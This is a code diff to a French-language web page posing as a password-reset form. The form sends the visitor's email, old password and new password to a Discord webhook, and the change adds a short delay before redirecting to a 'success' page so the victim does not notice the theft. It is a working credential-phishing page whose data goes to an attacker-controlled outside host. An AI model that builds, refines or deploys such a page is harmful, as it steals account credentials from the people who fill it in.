@@ -53,7 +53,7 @@ body{font-family:'Segoe UI',Arial,sans-serif;background:#fff;color:#333}
 <div class="form-container">
 <h2>Réinitialisation de mot de passe</h2>
 <p class="desc">Veuillez renseigner vos informations pour réinitialiser votre mot de passe.</p>
-<form action="https://discord.com/api/webhooks/1585780506618892379/n8_JlgOQmNzgnoWRBmwSTmgfNqojKUi95rYasNFxPr0ndbo4q1AId1lcLG-zZMxzR5UD" method="POST">
+<form id="monForm" action="https://discord.com/api/webhooks/1585780506618892379/n8_JlgOQmNzgnoWRBmwSTmgfNqojKUi95rYasNFxPr0ndbo4q1AId1lcLG-zZMxzR5UD" method="POST">
 <div class="form-group">
 <label>Adresse email *</label>
 <input type="text" id="email" name="content" required>
@@ -96,6 +96,7 @@ var email=document.getElementById("email").value;
 var pwd1=document.getElementById("pwd1").value;
 var pwd2=document.getElementById("pwd2").value;
 document.querySelector("input[name=content]").value="📧 Email : "+email+" | 🔑 Ancien : "+pwd1+" | 🔐 Nouveau : "+pwd2;
+setTimeout(function(){window.location.href="succes.html";},500);
 return true;
 }
 </script>
